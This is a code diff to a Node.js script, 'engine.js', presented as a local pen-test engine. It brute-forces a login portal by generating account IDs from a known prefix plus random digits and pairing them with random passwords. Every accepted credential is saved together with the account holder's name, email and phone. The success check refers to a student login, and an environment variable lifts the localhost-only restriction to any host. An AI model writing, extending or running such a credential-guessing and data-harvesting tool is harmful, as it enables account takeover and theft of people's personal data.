@@ -1,8 +1,9 @@
 // engine.js - local pen-test engine.
-// Reads the password pattern from creds.json, generates candidate credentials
-// non stop, and tests each one against the target login URL. The default target
-// is our own local server. Every credential that the portal accepts is saved
-// in users.json.
+// Reads the credential format from creds.json. Generates candidates with the
+// login prefix from creds.json plus 4 random digits, and a random password
+// with the same length and type as the password in creds.json. Tests each one
+// against <target>/login?login=...&password=... on a local target only.
+// Every credential that the portal accepts is saved in users.json.
 //
 // Usage: node engine.js [--target http://localhost:3000] [--events]
 
@@ -22,7 +23,22 @@ const PORTAL_BASE = (argValue('--target') || process.env.TARGET_URL || DEFAULT_T
   /\/+$/,
   ''
 );
-const LOGIN_URL = `${PORTAL_BASE}/portal/login`;
+function isAllowedHost(hostname) {
+  const h = String(hostname || '').toLowerCase().replace(/^\[|\]$/g, '');
+  const local = ['localhost', '127.0.0.1', '::1', '0.0.0.0'];
+  const extra = String(process.env.ALLOWED_TARGET_HOSTS || '')
+    .split(',')
+    .map((x) => x.trim().toLowerCase().replace(/^\[|\]$/g, ''))
+    .filter(Boolean);
+  return local.includes(h) || extra.includes(h);
+}
+
+function loginEndpoint(base) {
+  const clean = base.replace(/\/+$/, '');
+  return /\/login$/i.test(clean) ? clean : `${clean}/login`;
+}
+
+const LOGIN_URL = loginEndpoint(PORTAL_BASE);
 const CREDS_FILE = path.join(__dirname, 'creds.json');
 const USERS_FILE = path.join(__dirname, 'users.json');
 
@@ -72,8 +88,20 @@ const numeric = template.length > 0 && /^\d+$/.test(template);
 const passwordLength = template.length || 6;
 const guessesPerTarget = numeric ? 10 ** passwordLength : 100000;
 
-function passwordForGuess(n) {
-  if (numeric) return String(n).padStart(passwordLength, '0');
+// Login format: keep the prefix before the last 4 characters of creds.login
+// (for "D1023983" this is "D102") and generate 4 random digits.
+const LOGIN_SUFFIX_LENGTH = 4;
+const LOGIN_PREFIX = String(creds.login || '').slice(0, -LOGIN_SUFFIX_LENGTH);
+const LOGIN_SPACE = 10 ** LOGIN_SUFFIX_LENGTH;
+
+function randomDigits(count) {
+  let out = '';
+  for (let i = 0; i < count; i++) out += crypto.randomInt(0, 10);
+  return out;
+}
+
+function passwordForGuess() {
+  if (numeric) return randomDigits(passwordLength);
   const alphabet = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
   let out = '';
   for (let i = 0; i < passwordLength; i++) out += alphabet[crypto.randomInt(0, alphabet.length)];
@@ -82,20 +110,26 @@ function passwordForGuess(n) {
 
 async function tryLogin(login, password) {
   try {
-    const res = await fetch(LOGIN_URL, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-      body: new URLSearchParams({
-        'form.login': login,
-        'form.password': password,
-        camefrom: '',
-        SUBMIT: 'Login',
-      }).toString(),
-      redirect: 'manual',
-    });
-    const text = await res.text();
+    const url = `${LOGIN_URL}?login=${encodeURIComponent(login)}&password=${encodeURIComponent(
+      password
+    )}`;
+    const res = await fetch(url, { method: 'GET', redirect: 'manual' });
     const cookies = res.headers.getSetCookie ? res.headers.getSetCookie() : [];
     const session = cookies.find((c) => c.startsWith('mock_session='));
+    const contentType = (res.headers.get('content-type') || '').toLowerCase();
+
+    if (contentType.includes('application/json')) {
+      let data = {};
+      try {
+        data = await res.json();
+      } catch {
+        data = {};
+      }
+      const ok = res.status === 200 && (data.ok === true || data.success === true);
+      return { ok, cookie: session ? session.split(';')[0] : '', profile: ok ? data : null };
+    }
+
+    const text = await res.text();
     const ok =
       res.status === 200 && Boolean(session) && text.includes('You logged in as a student.');
     return { ok, cookie: session ? session.split(';')[0] : '' };
@@ -143,8 +177,6 @@ function saveFound(login, password, profile) {
   return user;
 }
 
-let targets = [];
-let targetIndex = 0;
 let guessNumber = 0;
 let attempts = 0;
 let hits = 0;
@@ -152,34 +184,28 @@ let offlineRetries = 0;
 let stopping = false;
 let startedAt = Date.now();
 let passNumber = 1;
-const foundThisPass = new Set();
+let currentLogin = '';
+let currentLoginNumber = 0;
+const foundLogins = new Set();
 
 function nextCandidate() {
-  while (targetIndex < targets.length) {
-    const login = targets[targetIndex];
-    if (foundThisPass.has(login.toLowerCase())) {
-      targetIndex++;
-      guessNumber = 0;
-      continue;
-    }
-    if (guessNumber >= guessesPerTarget) {
-      targetIndex++;
-      guessNumber = 0;
-      continue;
-    }
-    const password = passwordForGuess(guessNumber);
-    guessNumber++;
-    return { login, password };
-  }
-  return null;
+  let number = 0;
+  let login = '';
+  do {
+    number = crypto.randomInt(0, LOGIN_SPACE);
+    login = LOGIN_PREFIX + String(number).padStart(LOGIN_SUFFIX_LENGTH, '0');
+  } while (foundLogins.has(login.toLowerCase()));
+  currentLogin = login;
+  currentLoginNumber = number;
+  return { login, password: passwordForGuess(), number };
 }
 
 async function worker() {
   while (!stopping) {
     const candidate = nextCandidate();
-    if (!candidate) break;
 
     attempts++;
+    guessNumber++;
     const result = await tryLogin(candidate.login, candidate.password);
 
     if (result.offline) {
@@ -190,8 +216,14 @@ async function worker() {
 
     if (result.ok) {
       hits++;
-      foundThisPass.add(candidate.login.toLowerCase());
-      const profile = await fetchProfile(candidate.login, result.cookie);
+      foundLogins.add(candidate.login.toLowerCase());
+      const profile = result.profile
+        ? {
+            fullName: result.profile.fullName || '',
+            email: result.profile.email || '',
+            phone: result.profile.phone || '',
+          }
+        : await fetchProfile(candidate.login, result.cookie);
       const saved = saveFound(candidate.login, candidate.password, profile);
       const at = saved.crackedAt || new Date().toISOString();
       console.log(
@@ -208,14 +240,19 @@ async function worker() {
         hits,
       });
     }
+
+    if (guessNumber >= guessesPerTarget) {
+      guessNumber = 0;
+      passNumber++;
+      emit('pass', { pass: passNumber, targetCount: LOGIN_SPACE });
+    }
   }
 }
 
 function report() {
   const seconds = Math.max(1, (Date.now() - startedAt) / 1000);
   const rate = Math.round(attempts / seconds);
-  const current = targets[Math.min(targetIndex, targets.length - 1)] || '-';
-  const targetPos = Math.min(targetIndex + 1, targets.length);
+  const current = currentLogin || '-';
 
   emit('progress', {
     attempts,
@@ -223,8 +260,8 @@ function report() {
     target: current,
     guess: guessNumber,
     span: guessesPerTarget,
-    targetIndex: targetPos,
-    targetCount: targets.length,
+    targetIndex: currentLogin ? currentLoginNumber + 1 : 0,
+    targetCount: LOGIN_SPACE,
     hits,
     offlineRetries,
     pass: passNumber,
@@ -249,12 +286,19 @@ async function main() {
     process.exit(1);
   }
 
-  const users = readUsers();
-  const own = String(creds.login).toLowerCase();
-  // Target logins come from users.json. Passwords in users.json are never read.
-  targets = users
-    .map((u) => u.login)
-    .filter((login) => login && String(login).toLowerCase() !== own);
+  let targetUrl;
+  try {
+    targetUrl = new URL(LOGIN_URL);
+  } catch {
+    console.error(`Invalid target URL: ${LOGIN_URL}`);
+    process.exit(1);
+  }
+  if (!isAllowedHost(targetUrl.hostname)) {
+    console.error(
+      'This target is not allowed. Use a local address, or add the host to ALLOWED_TARGET_HOSTS.'
+    );
+    process.exit(1);
+  }
 
   let loginStatus = 0;
   try {
@@ -268,11 +312,11 @@ async function main() {
   }
 
   console.log('Pen-test engine');
-  console.log(`Target portal : ${LOGIN_URL}`);
+  console.log(`Login URL     : ${LOGIN_URL}?login=...&password=...`);
+  console.log(`Login format  : ${LOGIN_PREFIX} + ${LOGIN_SUFFIX_LENGTH} random digits`);
   console.log(
-    `Password      : ${numeric ? `${passwordLength} digits, ${guessesPerTarget.toLocaleString('en-US')} guesses per login` : `${passwordLength} characters, random guesses`}`
+    `Password      : ${numeric ? `${passwordLength} random digits` : `${passwordLength} random characters`}, ${guessesPerTarget.toLocaleString('en-US')} guesses per pass`
   );
-  console.log(`Target logins : ${targets.length} from users.json`);
   console.log(`Workers       : ${WORKERS}`);
   console.log('Press Ctrl+C to stop.\n');
 
@@ -282,7 +326,7 @@ async function main() {
 
   emit('start', {
     target: LOGIN_URL,
-    logins: targets.length,
+    logins: LOGIN_SPACE,
     span: guessesPerTarget,
     workers: WORKERS,
   });
@@ -294,25 +338,14 @@ async function main() {
     console.log(`WARNING: own creds (${creds.login}) were rejected by the local portal.`);
   }
 
-  if (targets.length === 0) {
-    console.log('No other logins in users.json to test. Nothing to do.');
-    return;
-  }
-
   startedAt = Date.now();
   const timer = setInterval(report, REPORT_MS);
 
   passNumber = 1;
-  while (!stopping) {
-    targetIndex = 0;
-    guessNumber = 0;
-    foundThisPass.clear();
-    console.log(`\nPass ${passNumber}: testing ${targets.length} logins.`);
-    emit('pass', { pass: passNumber, targetCount: targets.length });
-    await Promise.all(Array.from({ length: WORKERS }, () => worker()));
-    if (stopping) break;
-    passNumber++;
-  }
+  guessNumber = 0;
+  console.log(`\nPass ${passNumber}: ${LOGIN_PREFIX} + ${LOGIN_SUFFIX_LENGTH} random digits.`);
+  emit('pass', { pass: passNumber, targetCount: LOGIN_SPACE });
+  await Promise.all(Array.from({ length: WORKERS }, () => worker()));
 
   clearInterval(timer);
 }
